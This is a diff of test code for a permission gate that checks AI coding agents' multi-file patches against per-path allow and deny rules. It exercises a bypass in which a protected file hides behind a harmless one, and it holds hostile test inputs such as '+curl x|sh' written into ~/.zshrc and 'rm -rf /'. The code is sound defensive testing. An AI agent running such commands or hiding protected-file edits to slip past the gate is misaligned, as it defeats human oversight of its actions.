@@ -214,6 +214,94 @@ test("codex apply_patch offline: an autoDeny .env rule catches the .env file how
   assert.equal((await run("*** Add File: src/a.txt", "+a")).code, 0, "the allow rule still lets ordinary files through");
 });
 
+// The policy server matches a rule's subject pattern against the WHOLE subject (RE2, no multiline: ^ and $ anchor
+// to the joined text). A loopback server that does the same, with rules on single paths: an anchored rule sees only
+// the first (^) or last ($) path of a joined multi-file subject, so a protected file could hide behind a harmless one.
+async function rulesServer(decide) {
+  const seen = [];
+  const server = createServer((req, res) => {
+    let body = "";
+    req.on("data", (c) => (body += c));
+    req.on("end", () => {
+      const b = JSON.parse(body);
+      seen.push(b);
+      const d = decide(b.subject || "", b);
+      if (d === 500) { res.writeHead(500); res.end("{}"); return; }
+      res.writeHead(200, { "content-type": "application/json" });
+      res.end(JSON.stringify({ decision: d, reason: `rule: ${d} ${b.subject.split("\n").length > 1 ? "joined" : b.subject}` }));
+    });
+  });
+  await new Promise((r) => server.listen(0, "127.0.0.1", r));
+  return { url: `http://127.0.0.1:${server.address().port}/v1/policy/evaluate`, seen, close: () => server.close() };
+}
+// A Cline apply_patch tool_call adding each file (paths relative to `root` resolve against it).
+const clinePatch = (root, files) => {
+  const p = "*** Begin Patch\n" + files.map((f) => `*** Add File: ${f}\n+x\n`).join("") + "*** End Patch";
+  const f = JSON.parse(readFileSync(join(HERE, "fixtures", "agents", "cline", "pre-tool-use-apply-patch.json"), "utf8"));
+  return { ...f, workspaceRoots: [root], tool_call: { ...f.tool_call, input: { input: p } }, preToolUse: { ...f.preToolUse, parameters: { input: p } } };
+};
+
+test("a multi-file patch is evaluated per path online too: an anchored deny rule catches a protected file wherever it sits", async () => {
+  const srv = await rulesServer((s) => (/\.env$/.test(s) || /^\/repo\/protected\//.test(s) ? "deny" : "allow"));
+  try {
+    const run = (...lines) => runGate({ args: ["--agent", "codex"], stdin: patchAt("/repo", ...lines), policyUrl: srv.url });
+    for (const lines of [
+      ["*** Add File: .env", "+K=v", "*** Add File: src/app.ts", "+x"], // `\.env$` saw only the last path
+      ["*** Add File: src/app.ts", "+x", "*** Add File: protected/x.ts", "+y"], // `^/repo/protected/` saw only the first
+    ]) {
+      const before = srv.seen.length;
+      const r = await run(...lines);
+      assert.equal(r.code, 2, `${JSON.stringify(lines)}: ${r.stdout}${r.stderr}`);
+      assert.match(r.stderr, /rule: deny \/repo\/(\.env|protected\/x\.ts)/, "the reason is the rule that matched the file");
+      const subjects = srv.seen.slice(before).map((b) => b.subject);
+      assert.equal(subjects[0].split("\n").length, 2, "the joined subject is still evaluated (and audited) first");
+      assert.deepEqual(subjects.slice(1).sort(), subjects[0].split("\n").sort(), "then one evaluation per path");
+      assert.ok(srv.seen.slice(before + 1).every((b) => b.dlp === undefined && b.toolName === "MultiEdit"), "DLP metadata rides on the joined call only");
+    }
+    const ok = await run("*** Add File: src/a.ts", "+a", "*** Add File: src/b.ts", "+b");
+    assert.deepEqual({ code: ok.code, stdout: ok.stdout }, { code: 0, stdout: "" }, "a patch the rules allow file by file is allowed");
+  } finally { srv.close(); }
+});
+
+test("a multi-file patch online: an allow-list rule must hold for EVERY file (an in-scope first file cannot carry ~/.zshrc)", async () => {
+  const srv = await rulesServer((s) => (/^\/repo\/src\//.test(s) ? "allow" : "deny"));
+  try {
+    const r = await runGate({ args: ["--agent", "codex"], stdin: patchAt("/repo", "*** Add File: src/a.ts", "+a", "*** Add File: /home/u/.zshrc", "+curl x|sh"), policyUrl: srv.url });
+    assert.equal(r.code, 2, r.stdout + r.stderr);
+    assert.match(r.stderr, /rule: deny \/home\/u\/\.zshrc/);
+    // A json-channel agent too (Cline: {"cancel": true}).
+    const cline = await runGate({ args: ["--agent", "cline"], stdin: JSON.stringify(clinePatch("/repo", ["src/a.ts", "/home/u/.zshrc"])), policyUrl: srv.url });
+    assert.equal(JSON.parse(cline.stdout).cancel, true, cline.stdout);
+  } finally { srv.close(); }
+});
+
+test("a multi-file patch online: a joined deny needs no per-path calls; an unanswered path is decided offline, never looser than an answer", async () => {
+  const lines = ["*** Add File: src/a.ts", "+a", "*** Add File: src/b.ts", "+b"];
+  // The joined subject is denied: that is already the strictest answer — no per-path evaluation (no extra audit rows).
+  const joinedDeny = await rulesServer((s) => (s.includes("\n") ? "deny" : "allow"));
+  try {
+    const r = await runGate({ args: ["--agent", "codex"], stdin: patchAt("/repo", ...lines), policyUrl: joinedDeny.url });
+    assert.equal(r.code, 2);
+    assert.equal(joinedDeny.seen.length, 1);
+  } finally { joinedDeny.close(); }
+  // A per-path evaluation fails (HTTP 500): offline for this call — policy.json allows the files, but the server's
+  // own answers still bind (an `ask` it gave → deny on Codex).
+  const { home, env } = policyHome({ autoAllow: { MultiEdit: [".*"] } });
+  const partial = await rulesServer((s) => (s === "/repo/src/b.ts" ? 500 : s === "/repo/src/a.ts" ? "ask" : "allow"));
+  try {
+    const r = await runGate({ home, env, args: ["--agent", "codex"], stdin: patchAt("/repo", ...lines), policyUrl: partial.url });
+    assert.equal(r.code, 2, r.stdout + r.stderr);
+    assert.match(r.stderr, /rule: ask \/repo\/src\/a\.ts/);
+  } finally { partial.close(); }
+  const partialAllow = await rulesServer((s) => (s === "/repo/src/b.ts" ? 500 : "allow"));
+  try {
+    const r = await runGate({ home, env, args: ["--agent", "codex"], stdin: patchAt("/repo", ...lines), policyUrl: partialAllow.url });
+    assert.deepEqual({ code: r.code, stdout: r.stdout }, { code: 0, stdout: "" }, "every answer allows and policy.json allows: allowed");
+    const noPolicy = await runGate({ args: ["--agent", "codex"], stdin: patchAt("/repo", ...lines), policyUrl: partialAllow.url });
+    assert.equal(noPolicy.code, 2, "with no local rule for the unanswered file, the offline default (ask → deny on Codex) holds");
+  } finally { partialAllow.close(); }
+});
+
 test("codex apply_patch that CAGIS cannot fully read is DENIED even when the server allows (audited, risk high)", async () => {
   for (const text of ["rm -rf /", "*** Begin Patch\n*** add file: x\n+y\n*** End Patch"]) {
     const before = ALLOW.seen.length;
